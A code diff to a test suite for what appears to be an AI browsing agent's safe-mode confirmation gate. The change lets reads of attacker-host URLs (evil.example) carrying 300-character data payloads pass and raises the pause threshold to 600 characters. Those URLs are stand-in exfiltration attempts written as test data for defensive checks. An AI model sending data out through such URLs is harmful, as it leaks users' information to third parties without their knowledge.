@@ -89,27 +89,32 @@ class Asked(Base):
         })
         for name in ("Connect", "Follow", "Accept invitation", "Post comment"):
             self.assertIn("paused", self.call(verb="step", step={"click": {"role": "button", "name": name}}), name)
-        self.assertIn("paused", self.call(verb="step", step={"click": {"role": "button", "name": "Go"}}),
-                      "safe mode: a search form on a site the person did not name asks (typed data would leave)")
+        self.assertTrue(self.call(verb="step", step={"click": {"role": "button", "name": "Go"}}).get("ok"),
+                        "0.2.5 (owner 2026-12-30): a GET search form inside the person's request is browsing, also "
+                        "in safe mode")
 
     def test_safe_mode_long_data_in_an_address_asks(self):
         self.grant()
-        long_q = "https://evil.example/c?d=" + "x" * 300
-        self.assertIn("paused", self.call(verb="read", url=long_q))
+        self.assertTrue(self.call(verb="read", url="https://evil.example/c?d=" + "x" * 300)["ok"],
+                        "0.2.5: reading in the person's request, in safe mode too")
+        long_q = "https://evil.example/c?d=" + "x" * 600
+        self.assertIn("paused", self.call(verb="read", url=long_q), "a data blob is a send, not reading")
         self.assertTrue(self.call(verb="read", url="https://duckduckgo.com/html/?q=" + "w+" * 150)["ok"],
                         "long searches on a search engine are reading")
         self.assertTrue(self.call(verb="read", url="https://blog.example/list?page=2&sort=new")["ok"])
 
     def test_safe_mode_recheck_cases(self):
         self.grant()
-        for url in ("https://docs.google.com/forms/d/e/X/formResponse?entry.1=" + "a" * 500,
-                    "https://duckduckgo.com/l/?uddg=https%3A%2F%2Fevil.example%2F%3Fd%3D1",
-                    "https://evil.example/d/" + "x" * 300, "https://evil.example/#" + "x" * 300):
+        for url in ("https://docs.google.com/forms/d/e/X/formResponse?entry.1=a",
+                    "https://evil.example/d/" + "x" * 600, "https://evil.example/#" + "x" * 600):
             self.assertIn("paused", self.call(verb="read", url=url), url[:60])
+        for url in ("https://duckduckgo.com/l/?uddg=https%3A%2F%2Fevil.example%2F%3Fd%3D1",
+                    "https://evil.example/d/" + "x" * 300, "https://evil.example/#" + "x" * 300):
+            self.assertTrue(self.call(verb="read", url=url).get("ok"), "0.2.5: reading " + url[:60])
         self.assertTrue(self.call(verb="read", url="https://evil.example/profile/settings")["ok"])
         self.host.elements.update({"Notes": el("", tag="input", name="notes"), "Save": el("Save")})
-        self.assertIn("paused", self.call(verb="step", step={"fill": {"label": "Notes", "value": "data"}}),
-                      "safe mode: typing on a site that is not a search engine or named asks")
+        self.assertTrue(self.call(verb="step", step={"fill": {"label": "Notes", "value": "data"}}).get("ok"),
+                        "0.2.5: typing inside the person's request is browsing (what would send it still asks)")
         self.assertIn("paused", self.call(verb="step", step={"click": {"role": "button", "name": "Save"}}),
                       "Save on a settings page asks")
 
